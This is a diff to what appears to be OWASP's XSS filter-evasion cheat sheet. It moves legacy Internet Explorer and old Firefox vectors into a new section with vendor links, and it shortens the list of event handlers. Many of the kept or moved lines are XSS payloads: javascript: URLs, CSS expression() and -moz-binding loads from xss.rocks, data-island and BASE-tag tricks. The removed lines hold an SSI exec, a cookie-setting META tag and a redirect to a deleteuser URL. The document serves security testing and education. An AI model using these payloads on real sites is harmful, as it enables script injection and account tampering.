@@ -220,14 +220,6 @@ This particular variant is partially based on Ozh's protocol resolution bypass b
 
 (Submitted by Łukasz Pilorz)
 
-### Half Open HTML/JavaScript XSS Vector
-
-Unlike Firefox, the IE rendering engine (Trident) doesn't add extra data to your page, but it does allow the `javascript:` directive in images. This is useful as a vector because it doesn't require a close angle bracket. This assumes there is any HTML tag below where you are injecting this XSS vector. Even though there is no close `\>` tag the tags below it will close it. A note: this does mess up the HTML, depending on what HTML is beneath it. It gets around the following network intrusion detection system (NIDS) regex: `/((\\%3D)|(=))\[^\\n\]\*((\\%3C)|\<)\[^\\n\]+((\\%3E)|\>)/` because it doesn't require the end `\>`. As a side note, this was also affective against a real world XSS filter using an open ended `<IFRAME` tag instead of an `<IMG` tag.
-
-```html
-<IMG SRC="`<javascript:alert>`('XSS')"
-```
-
 ### Escaping JavaScript Escapes
 
 If an application is written to output some user information inside of a JavaScript (like the following: `<SCRIPT>var a="$ENV{QUERY\_STRING}";</SCRIPT>`) and you want to inject your own JavaScript into it but the server side application escapes certain quotes, you can circumvent that by escaping their escape character. When this gets injected it will read `<SCRIPT>var a="\\\\";alert('XSS');//";</SCRIPT>` which ends up un-escaping the double quote and causing the XSS vector to fire. The XSS locator uses this method:
@@ -262,30 +254,10 @@ This is a simple XSS vector that closes `<TITLE>` tags, which can encapsulate th
 <BODY BACKGROUND="javascript:alert('XSS')">
 ```
 
-#### IMG Dynsrc
-
-```html
-<IMG DYNSRC="javascript:alert('XSS')">
-```
-
 #### IMG Lowsrc
 
 ```html
 <IMG LOWSRC="javascript:alert('XSS')">
-```
-
-### List-style-image
-
-This esoteric attack focuses on embedding images for bulleted lists. It will only work in the IE rendering engine because of the JavaScript directive. Not a particularly useful XSS vector:
-
-```html
-<STYLE>li {list-style-image: url("javascript:alert('XSS')");}</STYLE><UL><LI>XSS</br>
-```
-
-### VBscript in an Image
-
-```html
-<IMG SRC='vbscript:msgbox("XSS")'>
 ```
 
 ### SVG Object Tag
@@ -310,113 +282,9 @@ This attack doesn't require using any variants of `javascript:` or `<SCRIPT...` 
 
 #### Attacks Using Event Handlers
 
-The attack with the BODY tag can be modified for use in similar XSS attacks to the one above (this is the most comprehensive list on the net, at the time of this writing). Thanks to Rene Ledosquet for the HTML+TIME updates.
+HTML event handler attributes, such as `onclick`, `onload`, and `onerror`, can execute JavaScript when triggered. These `on*` attributes can be used on almost any HTML element, and new event handlers may be introduced over time. Therefore, blocking event handlers by name is not a reliable way to prevent Cross-Site Scripting (XSS) attacks, as new or overlooked handlers may bypass such restrictions.
 
-The [Dottoro Web Reference](http://help.dottoro.com/) also has a nice [list of events in JavaScript](http://help.dottoro.com/ljfvvdnm.php).
-
-- `onAbort()` (when user aborts the loading of an image)
-- `onActivate()` (when object is set as the active element)
-- `onAfterPrint()` (activates after user prints or previews print job)
-- `onAfterUpdate()` (activates on data object after updating data in the source object)
-- `onBeforeActivate()` (fires before the object is set as the active element)
-- `onBeforeCopy()` (attacker executes the attack string right before a selection is copied to the clipboard - attackers can do this with the `execCommand("Copy")` function)
-- `onBeforeCut()` (attacker executes the attack string right before a selection is cut)
-- `onBeforeDeactivate()` (fires right after the activeElement is changed from the current object)
-- `onBeforeEditFocus()` (Fires before an object contained in an editable element enters a UI-activated state or when an editable container object is control selected)
-- `onBeforePaste()` (user needs to be tricked into pasting or be forced into it using the `execCommand("Paste")` function)
-- `onBeforePrint()` (user would need to be tricked into printing or attacker could use the `print()` or `execCommand("Print")` function).
-- `onBeforeUnload()` (user would need to be tricked into closing the browser - attacker cannot unload windows unless it was spawned from the parent)
-- `onBeforeUpdate()` (activates on data object before updating data in the source object)
-- `onBegin()` (the onbegin event fires immediately when the element's timeline begins)
-- `onBlur()` (in the case where another popup is loaded and window looses focus)
-- `onBounce()` (fires when the behavior property of the marquee object is set to "alternate" and the contents of the marquee reach one side of the window)
-- `onCellChange()` (fires when data changes in the data provider)
-- `onChange()` (select, text, or TEXTAREA field loses focus and its value has been modified)
-- `onClick()` (someone clicks on a form)
-- `onContextMenu()` (user would need to right click on attack area)
-- `onControlSelect()` (fires when the user is about to make a control selection of the object)
-- `onCopy()` (user needs to copy something or it can be exploited using the `execCommand("Copy")` command)
-- `onCut()` (user needs to copy something or it can be exploited using the `execCommand("Cut")` command)
-- `onDataAvailable()` (user would need to change data in an element, or attacker could perform the same function)
-- `onDataSetChanged()` (fires when the data set exposed by a data source object changes)
-- `onDataSetComplete()` (fires to indicate that all data is available from the data source object)
-- `onDblClick()` (user double-clicks a form element or a link)
-- `onDeactivate()` (fires when the activeElement is changed from the current object to another object in the parent document)
-- `onDrag()` (requires that the user drags an object)
-- `onDragEnd()` (requires that the user drags an object)
-- `onDragLeave()` (requires that the user drags an object off a valid location)
-- `onDragEnter()` (requires that the user drags an object into a valid location)
-- `onDragOver()` (requires that the user drags an object into a valid location)
-- `onDragDrop()` (user drops an object (e.g. file) onto the browser window)
-- `onDragStart()` (occurs when user starts drag operation)
-- `onDrop()` (user drops an object (e.g. file) onto the browser window)
-- `onEnd()` (the onEnd event fires when the timeline ends.
-- `onError()` (loading of a document or image causes an error)
-- `onErrorUpdate()` (fires on a data bound object when an error occurs while updating the associated data in the data source object)
-- `onFilterChange()` (fires when a visual filter completes state change)
-- `onFinish()` (attacker can create the exploit when marquee is finished looping)
-- `onFocus()` (attacker executes the attack string when the window gets focus)
-- `onFocusIn()` (attacker executes the attack string when window gets focus)
-- `onFocusOut()` (attacker executes the attack string when window looses focus)
-- `onHashChange()` (fires when the fragment identifier part of the document's current address changed)
-- `onHelp()` (attacker executes the attack string when users hits F1 while the window is in focus)
-- `onInput()` (the text content of an element is changed through the user interface)
-- `onKeyDown()` (user depresses a key)
-- `onKeyPress()` (user presses or holds down a key)
-- `onKeyUp()` (user releases a key)
-- `onLayoutComplete()` (user would have to print or print preview)
-- `onLoad()` (attacker executes the attack string after the window loads)
-- `onLoseCapture()` (can be exploited by the `releaseCapture()` method)
-- `onMediaComplete()` (When a streaming media file is used, this event could fire before the file starts playing)
-- `onMediaError()` (User opens a page in the browser that contains a media file, and the event fires when there is a problem)
-- `onMessage()` (fire when the document received a message)
-- `onMouseDown()` (the attacker would need to get the user to click on an image)
-- `onMouseEnter()` (cursor moves over an object or area)
-- `onMouseLeave()` (the attacker would need to get the user to mouse over an image or table and then off again)
-- `onMouseMove()` (the attacker would need to get the user to mouse over an image or table)
-- `onMouseOut()` (the attacker would need to get the user to mouse over an image or table and then off again)
-- `onMouseOver()` (cursor moves over an object or area)
-- `onMouseUp()` (the attacker would need to get the user to click on an image)
-- `onMouseWheel()` (the attacker would need to get the user to use their mouse wheel)
-- `onMove()` (user or attacker would move the page)
-- `onMoveEnd()` (user or attacker would move the page)
-- `onMoveStart()` (user or attacker would move the page)
-- `onOffline()` (occurs if the browser is working in online mode and it starts to work offline)
-- `onOnline()` (occurs if the browser is working in offline mode and it starts to work online)
-- `onOutOfSync()` (interrupt the element's ability to play its media as defined by the timeline)
-- `onPaste()` (user would need to paste or attacker could use the `execCommand("Paste")` function)
-- `onPause()` (the onpause event fires on every element that is active when the timeline pauses, including the body element)
-- `onPopState()` (fires when user navigated the session history)
-- `onPropertyChange()` (user or attacker would need to change an element property)
-- `onReadyStateChange()` (user or attacker would need to change an element property)
-- `onRedo()` (user went forward in undo transaction history)
-- `onRepeat()` (the event fires once for each repetition of the timeline, excluding the first full cycle)
-- `onReset()` (user or attacker resets a form)
-- `onResize()` (user would resize the window; attacker could auto initialize with something like: `<SCRIPT>self.resizeTo(500,400);</SCRIPT>`)
-- `onResizeEnd()` (user would resize the window; attacker could auto initialize with something like: `<SCRIPT>self.resizeTo(500,400);</SCRIPT>`)
-- `onResizeStart()` (user would resize the window; attacker could auto initialize with something like: `<SCRIPT>self.resizeTo(500,400);</SCRIPT>`)
-- `onResume()` (the onresume event fires on every element that becomes active when the timeline resumes, including the body element)
-- `onReverse()` (if the element has a repeatCount greater than one, this event fires every time the timeline begins to play backward)
-- `onRowsEnter()` (user or attacker would need to change a row in a data source)
-- `onRowExit()` (user or attacker would need to change a row in a data source)
-- `onRowDelete()` (user or attacker would need to delete a row in a data source)
-- `onRowInserted()` (user or attacker would need to insert a row in a data source)
-- `onScroll()` (user would need to scroll, or attacker could use the `scrollBy()` function)
-- `onSeek()` (the `onReverse` event fires when the timeline is set to play in any direction other than forward)
-- `onSelect()` (user needs to select some text - attacker could auto initialize with something like: `window.document.execCommand("SelectAll");`)
-- `onSelectionChange()` (user needs to select some text - attacker could auto initialize with something like: `window.document.execCommand("SelectAll");`)
-- `onSelectStart()` (user needs to select some text - attacker could auto initialize with something like: `window.document.execCommand("SelectAll");`)
-- `onStart()` (fires at the beginning of each marquee loop)
-- `onStop()` (user would need to press the stop button or leave the webpage)
-- `onStorage()` (storage area changed)
-- `onSyncRestored()` (user interrupts the element's ability to play its media as defined by the timeline to fire)
-- `onSubmit()` (requires attacker or user submits a form)
-- `onTimeError()` (user or attacker sets a time property, such as dur, to an invalid value)
-- `onTrackChange()` (user or attacker changes track in a playList)
-- `onUndo()` (user went backward in undo transaction history)
-- `onUnload()` (as the user clicks any link or presses the back button or attacker forces a click)
-- `onURLFlip()` (this event fires when an Advanced Streaming Format (ASF) file, played by a HTML+TIME (Timed Interactive Multimedia Extensions) media tag, processes script commands embedded in the ASF file)
-- `seekSegmentTime()` (this is a method that locates the specified point on the element's segment time line and begins playing from that point. The segment consists of one repetition of the time line including reverse play using the AUTOREVERSE attribute.)
+For more information, see [MDN Event Handler Attributes](https://developer.mozilla.org/en-US/docs/Web/HTML/Reference/Attributes#event_handler_attributes). For effective XSS prevention techniques, refer to the [OWASP Cross Site Scripting Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html).
 
 #### BGSOUND
 
@@ -453,39 +321,6 @@ to hack Google Desktop. As a side note, you can remove the end `</STYLE>` tag if
 <STYLE>@import'http://xss.rocks/xss.css';</STYLE>
 ```
 
-#### Remote style sheet part 3
-
-This only works in Gecko rendering engines and works by binding an XUL file to the parent page.
-
-```html
-<STYLE>BODY{-moz-binding:url("http://xss.rocks/xssmoz.xml#xss")}</STYLE>
-```
-
-### STYLE Tags that Breaks Up JavaScript for XSS
-
-This XSS at times sends IE into an infinite loop of alerts:
-
-```html
-<STYLE>@im\port'\ja\vasc\ript:alert("XSS")';</STYLE>
-```
-
-### STYLE Attribute that Breaks Up an Expression
-
-```html
-<IMG STYLE="xss:expr/*XSS*/ession(alert('XSS'))">
-```
-
-(Created by Roman Ivanov)
-
-### IMG STYLE with Expressions
-
-This is really a hybrid of the last two XSS vectors, but it really does show how hard STYLE tags can be to parse apart. This can send IE into a loop:
-
-```html
-exp/*<A STYLE='no\xss:noxss("*//*");
-xss:ex/*XSS*//*/*/pression(alert("XSS"))'>
-```
-
 ### STYLE Tag using Background-image
 
 ```html
@@ -497,22 +332,6 @@ xss:ex/*XSS*//*/*/pression(alert("XSS"))'>
 ```html
 <STYLE type="text/css">BODY{background:url("javascript:alert('XSS')")}</STYLE>
 <STYLE type="text/css">BODY{background:url("<javascript:alert>('XSS')")}</STYLE>
-```
-
-### Anonymous HTML with STYLE Attribute
-
-The IE rendering engine doesn't really care if the HTML tag you build exists or not, as long as it starts with an open angle bracket and a letter:
-
-```html
-<XSS STYLE="xss:expression(alert('XSS'))">
-```
-
-### Local htc File
-
-This is a little different than the last two XSS vectors because it uses an .htc file that must be on the same server as the XSS vector. This example file works by pulling in the JavaScript and running it as part of the style attribute:
-
-```html
-<XSS STYLE="behavior: url(xss.htc);">
 ```
 
 ### US-ASCII Encoding
@@ -607,40 +426,6 @@ This has been modified slightly to obfuscate the URL parameter:
 
 (Original vulnerability was found by Renaud Lifchitz as a vulnerability in Hotmail)
 
-#### DIV Background-image Plus Extra Characters
-
-RSnake built a quick XSS fuzzer to detect any erroneous characters that are allowed after the open parenthesis but before the JavaScript directive in IE. These are in decimal but you can include hex and add padding of course. (Any of the following chars can be used: 1-32, 34, 39, 160, 8192-8.13, 12288, 65279):
-
-```html
-<DIV STYLE="background-image: url(javascript:alert('XSS'))">
-```
-
-#### DIV Expression
-
-A variant of this attack was effective against a real-world XSS filter by using a newline between the colon and `expression`:
-
-```html
-<DIV STYLE="width: expression(alert('XSS'));">
-```
-
-### Downlevel-Hidden Block
-
-Only works on the IE rendering engine - Trident. Some websites consider anything inside a comment block to be safe and therefore does not need to be removed, which allows our XSS vector to exist. Or the system might try to add comment tags around something in a vain attempt to render it harmless. As we can see, that probably wouldn't do the job:
-
-```js
-<!--[if gte IE 4]>
-<SCRIPT>alert('XSS');</SCRIPT>
-<![endif]-->
-```
-
-### BASE Tag
-
-(Works on IE in safe mode) This attack needs the `//` to comment out the next characters so you won't get a JavaScript error and your XSS tag will render. Also, this relies on the fact that many websites uses dynamically placed images like `images/image.jpg` rather than full paths. If the path includes a leading forward slash like `/images/image.jpg`, you can remove one slash from this vector (as long as there are two to begin the comment this will work):
-
-```html
-<BASE HREF="javascript:alert('XSS');//">
-```
-
 ### OBJECT Tag
 
 If the system allows objects, you can also inject virus payloads that can infect the users, etc with the APPLET tag. The linked file is actually an HTML file that can contain your XSS:
@@ -659,89 +444,12 @@ This attack only works in Firefox:
 
 (Thanks to nEUrOO for this one)
 
-### XML Data Island with CDATA Obfuscation
-
-This XSS attack works only in IE:
-
-```html
-<XML ID="xss"><I><B><IMG SRC="javas<!-- -->cript:alert('XSS')"></B></I></XML>
-<SPAN DATASRC="#xss" DATAFLD="B" DATAFORMATAS="HTML"></SPAN>
-```
-
-### Locally hosted XML with embedded JavaScript that is generated using an XML data island
-
-This attack is nearly the same as above, but instead it refers to a locally hosted (on the same server) XML file that will hold your XSS vector. You can see the result here:
-
-```html
-<XML SRC="xsstest.xml" ID=I></XML>
-<SPAN DATASRC=#I DATAFLD=C DATAFORMATAS=HTML></SPAN>
-```
-
-### HTML+TIME in XML
-
-This attack only works in IE and remember that you need to be between HTML and BODY tags for this to work:
-
-```html
-<HTML><BODY>
-<?xml:namespace prefix="t" ns="urn:schemas-microsoft-com:time">
-<?import namespace="t" implementation="#default#time2">
-<t:set attributeName="innerHTML" to="XSS<SCRIPT DEFER>alert("XSS")</SCRIPT>">
-</BODY></HTML>
-```
-
-<!-- textlint-disable terminology -->
-(This is how Grey Magic hacked Hotmail and Yahoo!)
-<!-- textlint-enable terminology -->
-
 ### Assuming you can only fit in a few characters and it filters against `.js`
 
 This attack allows you to rename your JavaScript file to an image as an XSS vector:
 
 ```html
 <SCRIPT SRC="http://xss.rocks/xss.jpg"></SCRIPT>
-```
-
-### SSI (Server Side Includes)
-
-This requires SSI to be installed on the server to use this XSS vector. I probably don't need to mention this, but if you can run commands on the server there are no doubt much more serious issues:
-
-```js
-<!--#exec cmd="/bin/echo '<SCR'"--><!--#exec cmd="/bin/echo 'IPT SRC=http://xss.rocks/xss.js></SCRIPT>'"-->
-```
-
-### PHP
-
-This attack requires PHP to be installed on the server. Again, if you can run any scripts remotely like this, there are probably much more dire issues:
-
-```php
-<? echo('<SCR)';
-echo('IPT>alert("XSS")</SCRIPT>'); ?>
-```
-
-### IMG Embedded Commands
-
-This attack only works when this is injected (like a web-board) in a web page behind password protection and that password protection works with other commands on the same domain. This can be used to delete users, add users (if the user who visits the page is an administrator), send credentials elsewhere, etc. This is one of the lesser used but more useful XSS vectors:
-
-```html
-<IMG SRC="http://www.thesiteyouareon.com/somecommand.php?somevariables=maliciouscode">
-```
-
-#### IMG Embedded Commands part II
-
-This is more scary because there are absolutely no identifiers that make it look suspicious other than it is not hosted on your own domain. The vector uses a 302 or 304 (others work too) to redirect the image back to a command. So a normal `<IMG SRC="httx://badguy.com/a.jpg">` could actually be an attack vector to run commands as the user who views the image link. Here is the `.htaccess` (under Apache) line to accomplish the vector:
-
-```log
-Redirect 302 /a.jpg http://victimsite.com/admin.asp&deleteuser
-```
-
-(Thanks to Timo for part of this)
-
-### Cookie Manipulation
-
-This method is pretty obscure but there are a few examples where `<META` is allowed and it can be used to overwrite cookies. There are other examples of sites where instead of fetching the username from a database it is stored inside of a cookie to be displayed only to the user who visits the page. With these two scenarios combined you can modify the victim's cookie which will be displayed back to them as JavaScript (you can also use this to log people out or change their user states, get them to log in as you, etc):
-
-```html
-<META HTTP-EQUIV="Set-Cookie" Content="USERID=<SCRIPT>alert('XSS')</SCRIPT>">
 ```
 
 ### XSS Using HTML Quote Encapsulation
@@ -932,6 +640,167 @@ var title = "This is a regular title";
 ```
 
 As a result, in this example the main flaw is trusting the content_type in the `Share` page without proper encoding or validation. HTTP Parameter Pollution could increase impact of the XSS flaw by promoting it from a reflected XSS to a stored XSS.
+
+## Legacy Browser Vectors
+
+These historical examples rely on features of older Internet Explorer/Trident or Firefox/Gecko engines and document modes. They should not be assumed to work in current mainstream browsers. Microsoft Edge can still use the Trident engine for configured legacy sites in [IE mode](https://learn.microsoft.com/en-us/deployedge/edge-ie-mode), but support for any individual example depends on its document mode and configuration. Modern applications should use the defensive guidance in the [Cross Site Scripting Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html).
+
+Microsoft documents legacy [DYNSRC image attributes](https://learn.microsoft.com/en-us/openspecs/ie_standards/ms-html401e/3c2d4dc2-2b1d-4673-ab29-faae5d6ca314), [CSS expressions](https://learn.microsoft.com/en-us/openspecs/ie_standards/ms-css21e/817246d7-d470-4401-871a-41b97a844d7e), [HTML Component behaviors](https://learn.microsoft.com/en-us/previous-versions/windows/internet-explorer/ie-developer/platform-apis/ff975596%28v%3Dvs.85%29), [XML data islands](https://learn.microsoft.com/en-us/previous-versions/windows/desktop/ms766512%28v%3Dvs.85%29), and [HTML+TIME](https://learn.microsoft.com/en-us/previous-versions/windows/internet-explorer/ie-developer/platform-apis/ms533611%28v%3Dvs.85%29). Mozilla documents the [Firefox 67 restriction of `-moz-binding`](https://developer.mozilla.org/en-US/docs/Mozilla/Firefox/Releases/67).
+
+### Internet Explorer and Trident
+
+#### Half Open HTML/JavaScript XSS Vector
+
+Reported for the old IE/Trident HTML parser; the incomplete image tag relies on following markup to close it.
+
+```html
+<IMG SRC="`<javascript:alert>`('XSS')"
+```
+
+#### IMG Dynsrc
+
+The deprecated `DYNSRC` image attribute was introduced by IE; the JavaScript URL illustrates a historical IE vector.
+
+```html
+<IMG DYNSRC="javascript:alert('XSS')">
+```
+
+#### List-style-image
+
+Only old IE ran a `javascript:` URL set as a list bullet image.
+
+```html
+<STYLE>li {list-style-image: url("javascript:alert('XSS')");}</STYLE><UL><LI>XSS</br>
+```
+
+#### VBscript in an Image
+
+IE-era `vbscript:` URL handling is not supported as an ordinary feature of modern browsers.
+
+```html
+<IMG SRC='vbscript:msgbox("XSS")'>
+```
+
+#### STYLE Tags that Breaks Up JavaScript for XSS
+
+Old IE ran this escaped `@import` URL, sometimes in an endless loop of alerts.
+
+```html
+<STYLE>@im\port'\ja\vasc\ript:alert("XSS")';</STYLE>
+```
+
+#### STYLE Attribute that Breaks Up an Expression
+
+Obfuscation of the proprietary CSS `expression()` syntax used in old IE document modes.
+
+```html
+<IMG STYLE="xss:expr/*XSS*/ession(alert('XSS'))">
+```
+
+(Created by Roman Ivanov)
+
+#### IMG STYLE with Expressions
+
+An obfuscated CSS `expression()` variant that could send old IE into a loop of alerts.
+
+```html
+exp/*<A STYLE='no\xss:noxss("*//*");
+xss:ex/*XSS*//*/*/pression(alert("XSS"))'>
+```
+
+#### Anonymous HTML with STYLE Attribute
+
+Old IE parsed proprietary CSS expressions on unknown HTML element names.
+
+```html
+<XSS STYLE="xss:expression(alert('XSS'))">
+```
+
+#### Local htc File
+
+Old IE supported `behavior:` references to HTML Component (`.htc`) files; behavior depends on the referenced component.
+
+```html
+<XSS STYLE="behavior: url(xss.htc);">
+```
+
+#### DIV Background-image Plus Extra Characters
+
+Old IE accepted extra characters, such as spaces, control characters, and quotes, between `url(` and the `javascript:` URL, which helped slip past filters.
+
+```html
+<DIV STYLE="background-image: url(javascript:alert('XSS'))">
+```
+
+#### DIV Expression
+
+An example of proprietary CSS `expression()` syntax in older IE document modes.
+
+```html
+<DIV STYLE="width: expression(alert('XSS'));">
+```
+
+#### Downlevel-Hidden Block
+
+IE conditional comments were interpreted in older Trident document modes.
+
+```js
+<!--[if gte IE 4]>
+<SCRIPT>alert('XSS');</SCRIPT>
+<![endif]-->
+```
+
+#### BASE Tag (historical IE behavior)
+
+In some configurations, old IE resolved relative image paths, like `images/image.jpg`, against a `javascript:` base URL. The `//` comments out the rest of the path.
+
+```html
+<BASE HREF="javascript:alert('XSS');//">
+```
+
+#### XML Data Island with CDATA Obfuscation
+
+IE-era XML data islands could expose HTML through proprietary data-binding attributes.
+
+```html
+<XML ID="xss"><I><B><IMG SRC="javas<!-- -->cript:alert('XSS')"></B></I></XML>
+<SPAN DATASRC="#xss" DATAFLD="B" DATAFORMATAS="HTML"></SPAN>
+```
+
+#### Locally hosted XML with embedded JavaScript that is generated using an XML data island
+
+A related IE XML data-island example using a same-server XML source.
+
+```html
+<XML SRC="xsstest.xml" ID=I></XML>
+<SPAN DATASRC=#I DATAFLD=C DATAFORMATAS=HTML></SPAN>
+```
+
+#### HTML+TIME in XML
+
+The IE-specific HTML+TIME behavior and namespace are obsolete.
+
+```html
+<HTML><BODY>
+<?xml:namespace prefix="t" ns="urn:schemas-microsoft-com:time">
+<?import namespace="t" implementation="#default#time2">
+<t:set attributeName="innerHTML" to="XSS<SCRIPT DEFER>alert("XSS")</SCRIPT>">
+</BODY></HTML>
+```
+
+<!-- textlint-disable terminology -->
+(This is how Grey Magic hacked Hotmail and Yahoo!)
+<!-- textlint-enable terminology -->
+
+### Older Firefox and Gecko
+
+#### CSS -moz-binding in older Firefox/Gecko
+
+This historical XBL binding technique relied on older Gecko. Firefox 67 restricted `-moz-binding` to privileged browser and user-agent style sheets.
+
+```html
+<STYLE>BODY{-moz-binding:url("http://xss.rocks/xssmoz.xml#xss")}</STYLE>
+```
 
 ## Character Escape Sequences
 
